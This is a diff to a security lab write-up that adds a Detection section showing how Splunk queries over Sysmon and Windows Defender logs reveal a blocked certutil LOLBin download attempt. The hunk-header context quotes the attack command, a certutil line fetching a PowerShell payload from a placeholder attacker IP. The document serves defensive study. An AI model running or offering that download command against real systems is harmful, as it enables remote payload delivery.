@@ -87,6 +87,7 @@ certutil.exe -urlcache -split -f http://<Attacker_IP>:8080/update.ps1 payload.ps
 <br><br>
 
 ## Detection
+* SPL searches should be within the correct timeframe (usually **within the last 15 minutes**)
 
 ### Confirm that Windows Defender Recorded the Attack:
 * Go to **Windows Security → Virus & threat protection → Protection history**
@@ -99,6 +100,43 @@ certutil.exe -urlcache -split -f http://<Attacker_IP>:8080/update.ps1 payload.ps
 <br><br>
 
 ### Checking if Sysmon logged this Attempt in Splunk:
+```
+index=sysmon EventCode=1 Image="*\\certutil.exe" | table _time, User, ParentImage, CommandLine
+```
+| Line | What it does |
+| :--- | :--- |
+| `index=sysmon EventCode=1` | Filters search for only **process creation events** from Sysmon |
+| `Image="*\\certutil.exe"` | Filters search to only `certutil.exe` process events |
+| `table _time, User, ParentImage, CommandLine` | Makes a table with columns for **time of event**, **which user created the event**, **what launched it** (filepath), and the **full command** |
 
+<br>
 
+**Results:**
+![Sysmon certutil Process Creation Search](../images/certutil-command-notfound-splunk.png)
+* This shows **no results** for `certutil.exe` Sysmon process creation events
+    * Showcases that Microsoft Defender took action and blocked the malicious command **before** the process could even be logged by Sysmon
 
+<br><br>
+
+### Check Window Defender's Logs in Splunk:
+```
+index=wineventlog source="*Windows Defender*" (EventCode=1116 OR EventCode=1117) | table _time, EventCode, Message
+```
+| Line | What it does |
+| :--- | :--- |
+| `index=wineventlog source="*Windows Defender*"` | From the index `wineventlog`, this narrows down logs that has names containing "Windows Defender" |
+| `EventCode=1116` | Windows Defender **detected** a threat |
+| `EventCode=1117` | Defender successfully **took action** on a threat |
+| `table _time, EventCode, Message` | Creates a table with columns of **time of event**, the **event code**, and **Microsoft Defenders threat description/message** |
+
+<br>
+
+**Results:**
+![Microsoft Defenders Splunk Search](../images/microsoft-defenders-LOLBin-detection.png)
+* Search displays **one event with EventCode 1117** and **one event with EventCode=1116** occuring at around the same time (`2026-12-28 13:54` to `2026-12-28 13:55`) as the actual attack occurence
+    * This shows that Microsoft Defender's first **detected** the malicious command (EventCode=1116 at `2026-12-28 13:54:46`), then took actions on the threat (EventCode=1117 at `2026-12-28 13:55:02`)
+* Shows no "`Message`" due to a highly probable **wrong fieldname**
+
+<br><br>
+
+## Analyst Assessment
